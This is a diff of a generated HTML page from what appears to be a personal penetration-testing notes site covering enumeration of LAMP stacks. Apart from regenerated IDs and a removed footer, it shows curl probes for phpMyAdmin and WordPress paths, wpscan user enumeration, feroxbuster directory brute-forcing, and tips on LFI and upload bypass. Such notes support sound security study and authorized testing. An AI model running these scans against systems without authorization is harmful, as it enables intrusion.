-var copyBtnbtn_055930aff6dd4d8e834891466efafddb=document.querySelector('button[name=btn_055930aff6dd4d8e834891466efafddb]');
-copyBtnbtn_055930aff6dd4d8e834891466efafddb.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# Common paths\ncurl http://$IP/phpmyadmin/\ncurl http://$IP/pma/\ncurl http://$IP/mysql/\n`);copyBtnbtn_055930aff6dd4d8e834891466efafddb.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_055930aff6dd4d8e834891466efafddb.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_e7fc3ec9db6447c69d9955ebd1fc6a98=document.querySelector('button[name=btn_e7fc3ec9db6447c69d9955ebd1fc6a98]');
+copyBtnbtn_e7fc3ec9db6447c69d9955ebd1fc6a98.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# Common paths\ncurl http://$IP/phpmyadmin/\ncurl http://$IP/pma/\ncurl http://$IP/mysql/\n`);copyBtnbtn_e7fc3ec9db6447c69d9955ebd1fc6a98.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_e7fc3ec9db6447c69d9955ebd1fc6a98.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
@@ -1414,19 +1396,19 @@ file write — equivalent to a shell.
 </p>
 </div>
 </div>
-<div id="outline-container-org57c77ca" class="outline-3">
-<h3 id="org57c77ca">WordPress and Common CMS</h3>
-<div class="outline-text-3" id="text-org57c77ca">
+<div id="outline-container-org50c67ad" class="outline-3">
+<h3 id="org50c67ad">WordPress and Common CMS</h3>
+<div class="outline-text-3" id="text-org50c67ad">
 <p>
 LAMP stacks frequently run WordPress, Joomla, or Drupal. Check:
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_32202750e9b0466dbf4a0b6c27e548fa>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_44641e62eabe4f60b027f28dcfe39f0f>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_32202750e9b0466dbf4a0b6c27e548fa=document.querySelector('button[name=btn_32202750e9b0466dbf4a0b6c27e548fa]');
-copyBtnbtn_32202750e9b0466dbf4a0b6c27e548fa.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# WordPress detection\ncurl http://$IP/wp-login.php\ncurl http://$IP/wp-admin/\ncurl http://$IP/xmlrpc.php\n\n# WPScan for WordPress enumeration\nwpscan --url http://$IP --enumerate u,p,t\n`);copyBtnbtn_32202750e9b0466dbf4a0b6c27e548fa.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_32202750e9b0466dbf4a0b6c27e548fa.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_44641e62eabe4f60b027f28dcfe39f0f=document.querySelector('button[name=btn_44641e62eabe4f60b027f28dcfe39f0f]');
+copyBtnbtn_44641e62eabe4f60b027f28dcfe39f0f.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# WordPress detection\ncurl http://$IP/wp-login.php\ncurl http://$IP/wp-admin/\ncurl http://$IP/xmlrpc.php\n\n# WPScan for WordPress enumeration\nwpscan --url http://$IP --enumerate u,p,t\n`);copyBtnbtn_44641e62eabe4f60b027f28dcfe39f0f.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_44641e62eabe4f60b027f28dcfe39f0f.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
@@ -1442,9 +1424,9 @@ curl http://$<span style="color: var(--clr-variable); background-color: var(--bg
 </div>
 </div>
 </div>
-<div id="outline-container-org0888f51" class="outline-2">
-<h2 id="org0888f51">Enumeration Tips</h2>
-<div class="outline-text-2" id="text-org0888f51">
+<div id="outline-container-org0e523f5" class="outline-2">
+<h2 id="org0e523f5">Enumeration Tips</h2>
+<div class="outline-text-2" id="text-org0e523f5">
 <ul class="org-ul">
 <li>Always check for <code>phpinfo.php</code>, <code>info.php</code>, <code>test.php</code> —
 extremely common and reveals full PHP and server configuration</li>
@@ -1459,11 +1441,11 @@ applications</li>
 </ul>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_8c52d4e769b04559ade9799ea493feba>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_3f3df0db57ad461584d72d2c54b2ff20>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_8c52d4e769b04559ade9799ea493feba=document.querySelector('button[name=btn_8c52d4e769b04559ade9799ea493feba]');
-copyBtnbtn_8c52d4e769b04559ade9799ea493feba.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`feroxbuster -u http://$IP \\\n  -w /usr/share/wordlists/seclists/Discovery/Web-Content/directory-list-2.3-medium.txt \\\n  -x php,html,txt,bak,old,zip,tar.gz\n`);copyBtnbtn_8c52d4e769b04559ade9799ea493feba.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_8c52d4e769b04559ade9799ea493feba.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_3f3df0db57ad461584d72d2c54b2ff20=document.querySelector('button[name=btn_3f3df0db57ad461584d72d2c54b2ff20]');
+copyBtnbtn_3f3df0db57ad461584d72d2c54b2ff20.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`feroxbuster -u http://$IP \\\n  -w /usr/share/wordlists/seclists/Discovery/Web-Content/directory-list-2.3-medium.txt \\\n  -x php,html,txt,bak,old,zip,tar.gz\n`);copyBtnbtn_3f3df0db57ad461584d72d2c54b2ff20.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_3f3df0db57ad461584d72d2c54b2ff20.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
@@ -1474,9 +1456,9 @@ let res = copyTextToClipboard(`feroxbuster -u http://$IP \\\n  -w /usr/share/wor
 </div></div>
 </div>
 </div>
-<div id="outline-container-orga4f5877" class="outline-2">
-<h2 id="orga4f5877">Tips</h2>
-<div class="outline-text-2" id="text-orga4f5877">
+<div id="outline-container-orgf871efd" class="outline-2">
+<h2 id="orgf871efd">Tips</h2>
+<div class="outline-text-2" id="text-orgf871efd">
 <ul class="org-ul">
 <li>LFI is the highest-value finding in a LAMP application — always
 test file parameters thoroughly including PHP wrappers</li>
@@ -1494,20 +1476,6 @@ upload bypass, or exposed phpMyAdmin — check all four early</li>
 </div>
 </div>
 <div id="postamble" class="status">
-<div id='generated-footer' class='generated'><footer>
- <nav>
-<div class='separator'></div>
-<a class='nav-author'href='https://gregoryhugaerts.github.io' >
-gregoryhugaerts.github.io
-</a>
-<input id='nav-toggle-bot' class='nav-toggle' type='checkbox'>
-<label class='nav-button' for='nav-toggle-bot'><span/></label>
-<div class='separator menu-sep'></div>
-<ul class='nav-list'>
-</ul>
-</nav>
-</footer>
-</div>
 <script type="text/javascript">
 <!--/*--><![CDATA[/*><!--*/
 if (!document.cookie.split('; ').find(r => r.startsWith('mode'))) {
@@ -1515,7 +1483,6 @@ document.cookie = 'mode=dark'
 }
 document.cookie = 'light=modus-operandi-tinted'
 document.cookie = 'dark=modus-vivendi-tinted'
-document.cookie = 'options=collapsing:t__src-lang:t';
 /*
 ;; nice-org-html.js
 ;;==============================================================================
